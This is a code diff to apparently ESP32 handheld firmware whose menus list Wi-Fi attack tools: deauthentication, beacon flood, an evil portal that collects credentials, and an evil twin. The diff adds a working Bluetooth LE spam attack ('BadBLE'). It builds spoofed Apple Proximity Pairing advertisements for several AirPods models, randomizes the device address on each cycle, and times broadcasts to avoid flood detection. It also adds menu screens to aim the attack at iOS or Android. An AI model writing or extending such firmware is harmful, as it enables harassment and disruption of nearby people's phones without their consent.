@@ -224,16 +224,38 @@ static void mat_draw(void){
 static bool ble_spam_active=false;
 static bool ble_stack_up=false;
 static TaskHandle_t ble_task_h=NULL;
+static volatile unsigned long ble_pkt_count=0;
 
 static void ble_gap_cb(esp_gap_ble_cb_event_t event, esp_ble_gap_cb_param_t *param){ (void)event; (void)param; }
 
-static const uint8_t apple_airpods_payload[] = {
-    0x4C,0x00,
-    0x07,0x19,
-    0x01,0x0C,
-    0x20, 0x75, 0xAA, 0x70, 0x01,
-    0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00
+/* Verified real Apple Proximity Pairing raw manufacturer-data payloads
+   (source: SpeastTV/BLE-Payloads, community-captured from real devices) */
+static const uint8_t apple_payload_airpods[] =
+    {0x07,0x19,0x07,0x02,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00};
+static const uint8_t apple_payload_airpods_pro[] =
+    {0x07,0x19,0x07,0x0e,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00};
+static const uint8_t apple_payload_airpods_max[] =
+    {0x07,0x19,0x07,0x0a,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00};
+static const uint8_t apple_payload_airpods_2[] =
+    {0x07,0x19,0x07,0x0f,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00};
+static const uint8_t apple_payload_airpods_3[] =
+    {0x07,0x19,0x07,0x13,0x20,0x75,0xaa,0x30,0x01,0x00,0x00,0x45,0x12,0x12,0x12,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00};
+
+static const uint8_t *apple_payloads[] = {
+    apple_payload_airpods,
+    apple_payload_airpods_pro,
+    apple_payload_airpods_max,
+    apple_payload_airpods_2,
+    apple_payload_airpods_3,
 };
+static const int apple_payload_lens[] = { 23,23,23,23,23 };
+#define N_APPLE_MODELS (sizeof(apple_payloads)/sizeof(apple_payloads[0]))
+
+static void build_apple_payload(uint8_t *out, int *outlen, int idx){
+    out[0]=0x4C; out[1]=0x00; /* Apple company ID, missing before */
+    memcpy(&out[2], apple_payloads[idx], apple_payload_lens[idx]);
+    *outlen = apple_payload_lens[idx] + 2;
+}
 
 static void ble_spam_task(void *arg){
     if(!ble_stack_up){
@@ -256,25 +278,31 @@ static void ble_spam_task(void *arg){
     };
 
     uint8_t adv_data[31];
+    uint8_t payload[24];
     while(ble_spam_active){
         esp_bd_addr_t rnd_addr;
         for(int i=0;i<6;i++) rnd_addr[i]=esp_random()&0xFF;
         rnd_addr[0] |= 0xC0;
         esp_ble_gap_set_rand_addr(rnd_addr);
 
+        int model_idx = esp_random()%N_APPLE_MODELS;
+        int plen=0;
+        build_apple_payload(payload,&plen,model_idx);
+
         int len=0;
         adv_data[len++]=2; adv_data[len++]=0x01; adv_data[len++]=0x06;
-        adv_data[len++]=sizeof(apple_airpods_payload)+1;
+        adv_data[len++]=plen+1;
         adv_data[len++]=0xFF;
-        memcpy(&adv_data[len], apple_airpods_payload, sizeof(apple_airpods_payload));
-        len += sizeof(apple_airpods_payload);
+        memcpy(&adv_data[len], payload, plen);
+        len += plen;
 
         esp_ble_gap_config_adv_data_raw(adv_data, len);
-        vTaskDelay(pdMS_TO_TICKS(30));
-        esp_ble_gap_start_advertising(&adv_params);
-        vTaskDelay(pdMS_TO_TICKS(200));
-        esp_ble_gap_stop_advertising();
         vTaskDelay(pdMS_TO_TICKS(50));
+        esp_ble_gap_start_advertising(&adv_params);
+        vTaskDelay(pdMS_TO_TICKS(2000)); /* advertise for 2s, like a real device would */
+        esp_ble_gap_stop_advertising();
+        vTaskDelay(pdMS_TO_TICKS(1500)); /* pause between devices, avoid flood-detection */
+        ble_pkt_count++;
     }
     ble_task_h=NULL;
     vTaskDelete(NULL);
@@ -904,7 +932,7 @@ typedef enum {
     SCR_EVIL_MENU, SCR_EVIL_SSID, SCR_EVIL_SSID_CUSTOM, SCR_EVIL_PAGE, SCR_EVIL_START, SCR_EVIL_RUN, SCR_EVIL_VIEW, SCR_EVIL_RESET, SCR_ROGUE_RUN,
     SCR_TOOLS_MENU, SCR_TOOLS_AP_INFO, SCR_TOOLS_ADV_SCAN,
     SCR_WIFI_MENU,
-    SCR_BLE_MENU,
+    SCR_BLE_MENU, SCR_BLE_PICK_OS, SCR_BLE_SPAM_RUN,
     SCR_GAMES_MENU, SCR_GAME_SNAKE, SCR_GAME_PONG, SCR_GAME_BREAKOUT, SCR_GAME_FLAPPY,
     SCR_ABOUT,
 } scr_t;
@@ -916,6 +944,11 @@ static const char *wifi_items[]={"Deauth","Scan Tools","Beacon Flood","Evil Port
 #define WIFI_N 5
 static const char *games_items[]={"Snake","Pong","Breakout","Flappy","< Back"};
 #define GAMES_N 5
+static const char *ble_items[]={"BadBLE","< Back"};
+#define BLE_N 2
+static const char *ble_os_items[]={"iOS","Android","< Back"};
+#define BLE_OS_N 3
+static int ble_target_os=0;
 static const char *deauth_items[]={"Deauth AP","Deauth Client","Deauth All","Adv Deauth","< Back"};
 #define DEAUTH_N 5
 static const char *evil_items[]={"Pick SSID","Pick Page","Start Portal","View Creds","Reset Creds","Evil Twin","< Back"};
@@ -1080,12 +1113,59 @@ static void ui_task(void *arg){
             break;
 
         case SCR_BLE_MENU:
-            titlebar("BLE");
-            ostr_si(4,20,"Coming Soon",1,false);
-            ostr_si(4,32,"BLE tools",1,false);
-            ostr_si(4,44,"in next update",1,false);
-            if(sel||up){ scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; }
+            draw_list(ble_items,BLE_N,"BLE");
+            if(up){ if(sel_idx>0) sel_idx--; else sel_idx=BLE_N-1; }
+            if(dn){ if(sel_idx<BLE_N-1) sel_idx++; else sel_idx=0; }
+            if(sel){
+                if(sel_idx==0){ scr=SCR_BLE_PICK_OS; sel_idx=0; sel_anim=0; anim_active=false; }
+                else { scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; }
+            }
             break;
+
+        case SCR_BLE_PICK_OS:
+            draw_list(ble_os_items,BLE_OS_N,"Target OS");
+            if(up){ if(sel_idx>0) sel_idx--; else sel_idx=BLE_OS_N-1; }
+            if(dn){ if(sel_idx<BLE_OS_N-1) sel_idx++; else sel_idx=0; }
+            if(sel){
+                if(sel_idx==BLE_OS_N-1){ scr=SCR_BLE_MENU; sel_idx=0; sel_anim=0; anim_active=false; }
+                else {
+                    ble_target_os=sel_idx;
+                    start_ble_spam();
+                    scr=SCR_BLE_SPAM_RUN; sel_idx=0; sel_anim=0; anim_active=false;
+                }
+            }
+            break;
+
+        case SCR_BLE_SPAM_RUN:{
+            static uint32_t pulse_last=0;
+            static int pulse_r=0;
+            if(now-pulse_last>60){ pulse_last=now; pulse_r=(pulse_r+1)%16; }
+
+            ostr_si(2,0,ble_target_os==0?"BadBLE: iOS":"BadBLE: Android",1,false);
+            char cbuf[16]; snprintf(cbuf,sizeof(cbuf),"#%lu",(unsigned long)ble_pkt_count);
+            ostr_si(128-strlen(cbuf)*6-2,0,cbuf,1,false);
+
+            int cx=64, cy=30;
+            for(int i=0;i<3;i++){
+                int rad = ((pulse_r + i*5) % 14) + 3;
+                int steps=24;
+                for(int a=0;a<steps;a++){
+                    float ang = (2.0f*3.14159f*a)/steps;
+                    int x = cx + (int)(rad*cosf(ang));
+                    int y = cy + (int)(rad*0.5f*sinf(ang));
+                    if(x>=0&&x<128&&y>=10&&y<50) opx(x,y,1);
+                }
+            }
+            opx(cx,cy-5,1);opx(cx,cy-4,1);opx(cx,cy-3,1);opx(cx,cy-2,1);
+            opx(cx,cy-1,1);opx(cx,cy,1);opx(cx,cy+1,1);opx(cx,cy+2,1);
+            opx(cx,cy+3,1);opx(cx,cy+4,1);opx(cx,cy+5,1);
+            opx(cx+1,cy-4,1);opx(cx+2,cy-3,1);opx(cx+1,cy-2,1);opx(cx-1,cy-1,1);
+            opx(cx+1,cy+1,1);opx(cx+2,cy+2,1);opx(cx+1,cy+3,1);opx(cx-1,cy+4,1);
+
+            ostr_si(4,56,"OK = stop",1,false);
+            if(sel){ stop_ble_spam(); scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+        }
 
         case SCR_ABOUT:
             titlebar("About");
